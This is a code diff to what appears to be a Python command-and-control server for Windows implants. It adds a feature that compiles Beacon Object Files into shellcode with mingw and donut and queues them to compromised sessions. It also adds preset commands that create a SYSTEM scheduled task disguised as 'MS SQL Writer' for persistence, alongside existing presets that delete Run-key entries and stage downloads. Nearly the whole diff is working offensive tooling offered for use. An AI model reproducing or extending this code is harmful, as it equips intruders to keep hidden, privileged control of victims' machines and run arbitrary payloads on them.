@@ -51,11 +51,6 @@ _SESSION_WORDS_LOCK = threading.Lock()
 
 
 def _execasm_resolve_tool(user_arg):
-    """
-    Resolve a tool path for execasm. The logical path is always under /tools/ on the wire;
-    locally we accept foo.exe, tools/foo.exe, /tools/foo.exe, or an absolute path to an existing file.
-    Returns (local_abs_path_or_None, display_path_under_tools).
-    """
     raw = user_arg.strip()
     norm = raw.replace("\\", "/")
 
@@ -80,6 +75,45 @@ def _execasm_resolve_tool(user_arg):
         if os.path.exists(ap):
             return ap, display
     return None, display
+
+
+def _resolve_bof_file(user_arg):
+    raw = user_arg.strip()
+    if os.path.isabs(raw) and os.path.exists(raw):
+        return raw
+    if os.path.exists(raw):
+        return os.path.abspath(raw)
+    rel = raw.lstrip('/')
+    if rel.startswith('bofs/'):
+        rel = rel[5:]
+    candidate = os.path.join(_MOUSE_DIR, 'bofs', rel)
+    if os.path.exists(candidate):
+        return candidate
+    return None
+
+
+def _pack_bof_args(arg_parts):
+    buf = b''
+    for part in arg_parts:
+        if ':' not in part:
+            continue
+        typ, _, val = part.partition(':')
+        if typ == 'str':
+            enc = val.encode('utf-8') + b'\x00'
+            buf += struct.pack('<I', len(enc)) + enc
+        elif typ == 'wstr':
+            enc = val.encode('utf-16le') + b'\x00\x00'
+            buf += struct.pack('<I', len(enc)) + enc
+        elif typ == 'int':
+            buf += struct.pack('<i', int(val, 0))
+        elif typ == 'short':
+            buf += struct.pack('<h', int(val, 0))
+        elif typ == 'bin':
+            data = bytes.fromhex(val)
+            buf += struct.pack('<I', len(data)) + data
+    if not buf:
+        return b''
+    return struct.pack('<I', 4 + len(buf)) + buf
 
 
 def _load_session_word_lists():
@@ -130,6 +164,7 @@ MODULES_DIR = 'modules'
 PROMPT_TEXT = "trap ► "
 PROMPT_STYLE = "grey50"
 MODULES = {}
+BOFS = {}
 DEBUG_C2_PATHS = False
 _LAST_DEBUG_REQUEST_AT = {}
 
@@ -181,6 +216,10 @@ PRESETS = {
     'sql:kill':'taskkill /F /IM sqlwriter.exe',
     'sql:list':'tasklist /FI "IMAGENAME eq sqlwriter.exe"',
 
+    'schtasks:create':'schtasks /create /tn "MS SQL Writer" /tr "C:\\Windows\\Resources\\sqlwriter.exe" /rl HIGHEST /ru SYSTEM /sc ONCE /st 23:45 /f',
+    'schtasks:delete':'schtasks /delete /tn "MS SQL Writer" /f',
+    'schtasks:run':'schtasks /run /tn "MS SQL Writer"',
+
     'reg:token':'reg query "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System" /v LocalAccountTokenFilterPolicy',
     'reg:runkey':'reg query "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run"',
     'reg:killvpn':'reg delete "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run" /v "VMware User Process" /f',
@@ -204,6 +243,17 @@ def load_modules():
         if f.endswith('.bin'):
             name = f[:-4].lower()
             MODULES[name] = os.path.join(MODULES_DIR, f)
+
+
+def load_bofs():
+    BOFS.clear()
+    bofs_dir = os.path.join(_MOUSE_DIR, 'bofs')
+    if not os.path.isdir(bofs_dir):
+        return
+    for f in os.listdir(bofs_dir):
+        if f.endswith('.o'):
+            name = f[:-2].lower()
+            BOFS[name] = os.path.join(bofs_dir, f)
 
 
 class Session:
@@ -459,7 +509,7 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 log(f"[red3]⚞^. .^⚟[/red3][grey58]    ┃ [/grey58][red3]☼[/red3] [grey58]{session.display_id}{tag_text}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}\n")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
                     C2Handler._pt_completer.words = (
-                        COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+                        COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + list(BOFS.keys())
                         + [s.display_id for s in SESSIONS.values()]
                     )
 
@@ -623,11 +673,11 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
     def log_message(self, format, *args):
         pass
 
-COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'modules', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q']
+COMMANDS = ['mice', 'sessions', 'use', 'back', 'reset', 'modules', 'bofs', 'bof', 'task', 'execasm', 'download', 'debug', 'help', 'terminate', 's', 'q']
 
 class MouseLexer(Lexer):
     def lex_document(self, document):
-        all_cmds = set(COMMANDS) | set(PRESETS.keys()) | set(MODULES.keys())
+        all_cmds = set(COMMANDS) | set(PRESETS.keys()) | set(MODULES.keys()) | set(BOFS.keys())
         session_ids = set(SESSIONS.keys())
         def get_line(lineno):
             line = document.lines[lineno]
@@ -661,7 +711,7 @@ def _get_prompt():
 
 def command_input_thread():
     global PROMPT_TEXT, PROMPT_STYLE, CURRENT_SESSION_ID, DEBUG_C2_PATHS
-    all_words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys())
+    all_words = COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + list(BOFS.keys())
     pt_completer = WordCompleter(all_words, ignore_case=True)
     C2Handler._pt_completer = pt_completer
     session_pt = PromptSession(
@@ -744,9 +794,9 @@ def command_input_thread():
                         console.print(f"[grey58]\n ╰› {d}\n[/grey58]")
                         _pending_ui_sync(SESSIONS[tid])
                     else:
-                        console.print("[-] Invalid session token", style="red")
+                        console.print("[-] Invalid session token", style="red3")
                 else:
-                    console.print("[-] Usage: use <token>", style="red")
+                    console.print("[-] Usage: use <token>", style="red3")
                 continue
 
             elif base_cmd == 'back':
@@ -766,7 +816,7 @@ def command_input_thread():
                 elif arg == 'toggle':
                     DEBUG_C2_PATHS = not DEBUG_C2_PATHS
                 else:
-                    console.print("[-] Usage: debug [on|off|status]", style="red")
+                    console.print("[-] Usage: debug [on|off|status]", style="red3")
                     continue
                 state = 'on' if DEBUG_C2_PATHS else 'off'
                 console.print(f"[𝒊] Debug: {state}", style="grey50")
@@ -774,7 +824,7 @@ def command_input_thread():
 
             elif base_cmd == 'reset':
                 if CURRENT_SESSION_ID is None:
-                    console.print("[-] No session selected.", style="red")
+                    console.print("[-] No session selected.", style="red3")
                     continue
                 old_id = CURRENT_SESSION_ID
                 session = SESSIONS[old_id]
@@ -820,7 +870,7 @@ def command_input_thread():
                     + [s.display_id for s in SESSIONS.values()]
                 )
                 if not MODULES:
-                    console.print("[-] No modules found in modules/", style="red")
+                    console.print("[-] No modules found in modules/", style="red3")
                 else:
                     table = Table(border_style="grey35", header_style="grey50")
                     table.add_column("Module", style="sky_blue2")
@@ -834,9 +884,28 @@ def command_input_thread():
                     console.print(table)
                 continue
 
+            elif base_cmd == 'bofs':
+                load_bofs()
+                pt_completer.words = (
+                    COMMANDS + list(PRESETS.keys()) + list(MODULES.keys()) + list(BOFS.keys())
+                    + [s.display_id for s in SESSIONS.values()]
+                )
+                if not BOFS:
+                    console.print("[-] No BOFs found in bofs/", style="red3")
+                else:
+                    table = Table(border_style="grey35", header_style="grey50")
+                    table.add_column("Name", style="sky_blue2")
+                    table.add_column("File", style="grey74")
+                    table.add_column("Size", style="grey58", justify="right")
+                    for name, path in sorted(BOFS.items()):
+                        sz = os.path.getsize(path)
+                        table.add_row(name, os.path.basename(path), f"{sz} bytes")
+                    console.print(table)
+                continue
+
             elif base_cmd == 'mode':
                 if CURRENT_SESSION_ID is None:
-                    console.print("[-] No session selected.", style="red")
+                    console.print("[-] No session selected.", style="red3")
                     continue
                 session = SESSIONS[CURRENT_SESSION_ID]
                 if len(parts) > 1:
@@ -845,7 +914,7 @@ def command_input_thread():
                         session.mode = new_mode
                         console.print(f"[⊹] Mode set to: {new_mode}", style="sky_blue2")
                     else:
-                        console.print("[-] Invalid mode. Use 'raw' or 'ps'", style="red")
+                        console.print("[-] Invalid mode. Use 'raw' or 'ps'", style="red3")
                 else:
                     console.print(f"[*] Current mode: {session.mode}", style="grey74")
                 continue
@@ -860,7 +929,7 @@ def command_input_thread():
                 continue
 
             if CURRENT_SESSION_ID is None:
-                console.print("[-] No session selected.", style="red")
+                console.print("[-] No session selected.", style="red3")
                 continue
 
             session = SESSIONS[CURRENT_SESSION_ID]
@@ -881,7 +950,7 @@ def command_input_thread():
                     load_modules()
                     mod_path = MODULES.get('kill')
                 if not mod_path:
-                    console.print("[-] kill.bin not found in modules/", style="red")
+                    console.print("[-] kill.bin not found in modules/", style="red3")
                     continue
                 session.task_queue.insert(0, mod_path)
                 session.pending_label = 'terminate'
@@ -908,7 +977,7 @@ def command_input_thread():
                 if len(rest) < 1:
                     console.print(
                         "[-] Usage: execasm [--remote] <file.exe> [args...]  (paths under /tools/)",
-                        style="red",
+                        style="red3",
                     )
                 else:
                     local_exe, exe_path = _execasm_resolve_tool(rest[0])
@@ -917,7 +986,7 @@ def command_input_thread():
                         tools_hint = os.path.join(_MOUSE_DIR, 'tools')
                         console.print(
                             f"[-] File not found for {exe_path} (try {tools_hint}/ or /tools/)",
-                            style="red",
+                            style="red3",
                         )
                     else:
                         import subprocess, tempfile
@@ -930,7 +999,7 @@ def command_input_thread():
                                 donut_cmd += ['--params', asm_params]
                             r = subprocess.run(donut_cmd, capture_output=True, text=True, cwd=donut_dir)
                             if r.returncode != 0 or not os.path.exists(tmp_bin):
-                                console.print(f"[-] donut failed: {r.stderr.strip()}", style="red")
+                                console.print(f"[-] donut failed: {r.stderr.strip()}", style="red3")
                             else:
                                 payload = open(tmp_bin, 'rb').read()
                                 os.unlink(tmp_bin)
@@ -939,7 +1008,7 @@ def command_input_thread():
                                 if total_staged > _EXECASM_MAX_STAGED:
                                     console.print(
                                         f"[-] Donut payload too large ({total_staged} bytes wire); max {_EXECASM_MAX_STAGED} (~256 MiB staged).",
-                                        style="red",
+                                        style="red3",
                                     )
                                 else:
                                     staged = tag + struct.pack("<I", total_staged) + payload
@@ -963,7 +1032,97 @@ def command_input_thread():
                                         )
                                     _pending_ui_sync(session)
                         except FileNotFoundError:
-                            console.print("[-] go not found in PATH", style="red")
+                            console.print("[-] go not found in PATH", style="red3")
+
+            elif base_cmd == 'bof':
+                rest = parts[1:]
+                if len(rest) < 1:
+                    console.print(
+                        "[-] Usage: bof <file.o> [funcname] [str:v|wstr:v|int:v|short:v|bin:hex ...]",
+                        style="red3",
+                    )
+                else:
+                    bof_path = BOFS.get(rest[0].lower()) or _resolve_bof_file(rest[0])
+                    has_funcname = len(rest) > 1 and ':' not in rest[1]
+                    funcname  = rest[1] if has_funcname else 'go'
+                    arg_parts = rest[2:] if has_funcname else rest[1:]
+                    if bof_path is None:
+                        console.print(f"[-] BOF not found: {rest[0]}", style="red3")
+                    else:
+                        import subprocess, tempfile
+                        bof_bytes = open(bof_path, 'rb').read()
+                        arg_blob  = _pack_bof_args(arg_parts)
+
+                        bof_c_array = ', '.join(f'0x{b:02x}' for b in bof_bytes)
+                        arg_c_array = ', '.join(f'0x{b:02x}' for b in arg_blob) if arg_blob else '0x00'
+                        embed_h = (
+                            f'static const unsigned char _bof_bytes[] = {{{bof_c_array}}};\n'
+                            f'static const int _bof_size = {len(bof_bytes)};\n'
+                            f'static const char _bof_funcname[] = "{funcname}";\n'
+                            f'static const unsigned char _bof_args[] = {{{arg_c_array}}};\n'
+                            f'static const int _bof_args_size = {len(arg_blob)};\n'
+                        )
+
+                        coffload_dir = os.path.join(_MOUSE_DIR, 'bofs', 'COFFload')
+                        bof_runner_src = os.path.join(_MOUSE_DIR, 'bofs', 'bof_runner', 'bof_runner.c')
+                        tmp_embed  = tempfile.mktemp(suffix='.h')
+                        tmp_dll    = tempfile.mktemp(suffix='.dll')
+                        tmp_bin    = tempfile.mktemp(suffix='.bin')
+                        tmp_staged = tempfile.mktemp(suffix='.bin')
+                        try:
+                            with open(tmp_embed, 'w') as f:
+                                f.write(embed_h)
+
+                            gcc_cmd = [
+                                'x86_64-w64-mingw32-gcc',
+                                '-shared', '-o', tmp_dll,
+                                bof_runner_src,
+                                os.path.join(coffload_dir, 'COFFLoader.c'),
+                                os.path.join(coffload_dir, 'beacon_compatibility.c'),
+                                '-I', coffload_dir,
+                                '-DBOF_EMBEDDED',
+                                '-include', tmp_embed,
+                                '-Wall', '-O2', '-s',
+                            ]
+                            r = subprocess.run(gcc_cmd, capture_output=True, text=True)
+                            if r.returncode != 0:
+                                console.print(f"[-] Compile failed:\n{r.stderr.strip()}", style="red3")
+                            else:
+                                donut_dir = os.path.join(_MOUSE_DIR, 'helpers', 'server', 'generate')
+                                donut_cmd = [
+                                    'go', 'run', 'donut.go',
+                                    tmp_dll, tmp_bin,
+                                    '--arch', 'x64',
+                                ]
+                                r = subprocess.run(donut_cmd, capture_output=True, text=True, cwd=donut_dir)
+                                if r.returncode != 0 or not os.path.exists(tmp_bin):
+                                    console.print(f"[-] donut failed: {r.stderr.strip()}", style="red3")
+                                else:
+                                    payload      = open(tmp_bin, 'rb').read()
+                                    total_staged = 5 + len(payload)
+                                    if total_staged > _EXECASM_MAX_STAGED:
+                                        console.print(
+                                            f"[-] Payload too large ({total_staged} bytes)",
+                                            style="red3",
+                                        )
+                                    else:
+                                        staged = b'\xfb' + struct.pack('<I', total_staged) + payload
+                                        with open(tmp_staged, 'wb') as f:
+                                            f.write(staged)
+                                        session.task_queue.append(tmp_staged)
+                                        label = os.path.basename(bof_path)
+                                        session.pending_label = f"bof:{label}"
+                                        console.print(
+                                            f"[𝒊] Queued bof: {label} ({total_staged} bytes)",
+                                            style="grey50",
+                                        )
+                                        _pending_ui_sync(session)
+                        except FileNotFoundError as e:
+                            console.print(f"[-] Tool not found: {e}", style="red3")
+                        finally:
+                            for p in (tmp_embed, tmp_dll, tmp_bin):
+                                if os.path.exists(p):
+                                    os.unlink(p)
 
             elif base_cmd == 'task':
                 if len(cmd) > 5:
@@ -972,7 +1131,7 @@ def command_input_thread():
                     console.print(f"[𝒊] Queued task: {task_file}", style="grey50")
                     _pending_ui_sync(session)
                 else:
-                    console.print("[-] Usage: task <filename>", style="red")
+                    console.print("[-] Usage: task <filename>", style="red3")
 
             elif base_cmd == 'download':
                 if len(parts) > 1:
@@ -992,7 +1151,7 @@ def command_input_thread():
                     console.print(f"[𝒊] Queued download: {remote_path}", style="grey58")
                     _pending_ui_sync(session)
                 else:
-                    console.print("[-] Usage: download <remote_path>", style="red")
+                    console.print("[-] Usage: download <remote_path>", style="red3")
 
             else:
                 if session.mode == 'raw':
@@ -1010,7 +1169,7 @@ def command_input_thread():
         except EOFError:
             break
         except KeyboardInterrupt:
-            console.print(f"\n[*] Stopping...", style="red")
+            console.print(f"\n[*] Stopping...", style="red3")
             os._exit(0)
 
 class C2Server(http.server.ThreadingHTTPServer):
@@ -1038,10 +1197,11 @@ def _make_ssl_context(cert, key):
 def run():
     extra_args = _parse_argv(sys.argv)
     if extra_args:
-        console.print(f"[-] Unknown arguments: {' '.join(extra_args)}", style="red")
+        console.print(f"[-] Unknown arguments: {' '.join(extra_args)}", style="red3")
         console.print("[grey74]Usage: python3 mouse.py [--debug][/]", style="grey74")
         return
     load_modules()
+    load_bofs()
 
     server_address = (HOST, PORT)
     httpd = C2Server(server_address, C2Handler)
@@ -1066,7 +1226,7 @@ def run():
             console.print(f"[*] Listening on https://{HOST}:{PORT}", style="dark_sea_green4")
             sys.stdout.flush()
         else:
-             console.print("[!] Failed to generate certs. Exiting.", style="red")
+             console.print("[!] Failed to generate certs. Exiting.", style="red3")
              return
 
     input_thread = threading.Thread(target=command_input_thread, daemon=True)
@@ -1075,7 +1235,7 @@ def run():
     try:
         httpd.serve_forever()
     except KeyboardInterrupt:
-        console.print("\n[*] Stopping", style="red")
+        console.print("\n[*] Stopping", style="red3")
         httpd.server_close()
 
 if __name__ == '__main__':
